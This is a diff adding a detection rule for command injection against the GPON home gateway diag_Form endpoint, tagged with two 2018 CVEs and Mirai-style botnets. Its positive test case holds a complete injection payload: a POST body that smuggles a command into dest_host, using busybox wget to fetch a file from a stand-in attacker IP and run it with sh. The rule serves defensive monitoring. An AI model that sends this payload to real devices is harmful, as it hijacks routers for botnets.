@@ -1,0 +1,18 @@
+title: GPON router diag_Form command injection
+id: 511a3016-5469-4a84-950e-bf6cbf4bf96e
+status: stable
+description: Requests to the GPON home gateway diag_Form endpoint used to inject shell commands (Mirai-style botnets).
+author: obscura
+date: 2026-11-28
+logsource: {product: obscura, service: http, category: request}
+detection:
+  sel:
+    path_decoded|contains: /gponform/diag_form
+  condition: sel
+level: high
+tags: [cve.2018-10561, cve.2018-10562, attack.initial_access, attack.t1190]
+tests:
+  match:
+    - {proto: http, event: request, method: POST, path: '/GponForm/diag_Form?images/', body: 'XWebPageName=diag&diag_action=ping&dest_host=`busybox+wget+http://203.0.113.10/m`;sh'}
+  nomatch:
+    - {proto: http, event: request, method: GET, path: /login.html}
